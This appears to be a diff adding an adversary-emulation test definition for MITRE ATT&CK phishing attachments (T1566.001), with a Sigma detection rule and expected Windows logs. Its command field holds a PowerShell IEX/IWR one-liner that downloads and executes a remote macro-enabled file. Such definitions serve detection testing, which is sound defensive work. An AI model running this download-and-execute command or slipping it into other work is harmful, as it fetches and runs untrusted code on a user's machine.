@@ -1,0 +1,26 @@
+id: T1566.001
+name: Phishing Attachment - Macro-Enabled Document Download
+tactic: initial_access
+platform: windows
+risk_level: Low
+description: 'Atomic Red Team test: Phishing Attachment - Macro-Enabled Document Download. MITRE ATT&CK T1566.001 - Initial Access.'
+mitre_attack:
+  tactic: Initial Access
+  tactic_id: TA0001
+  technique: Phishing Attachment
+  subtechnique: '001'
+atomic_tests:
+- name: Phishing Attachment - Macro-Enabled Document Download
+  command: IEX (IWR 'https://raw.githubusercontent.test/redcanaryco/atomic-red-team/master/atomics/T1566.001/src/PhishingAttachment.xlsm')
+  cleanup: null
+  elevation_required: false
+  supported_platforms:
+  - windows
+detection:
+  sigma_rule: "title: Phishing Attachment - Macro-Enabled Document Download\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: '\\powershell.exe'\n\
+    \    CommandLine|contains: 'IWR'\n  condition: selection\n"
+  expected_logs:
+  - source: Security
+    event_id: 4688
+    description: Process creation event for Phishing Attachment - Macro-Enabled Document Download
+demo_output: ERROR (Blocked by ASR/AMSI/AV) - Script contains malicious content and has been blocked
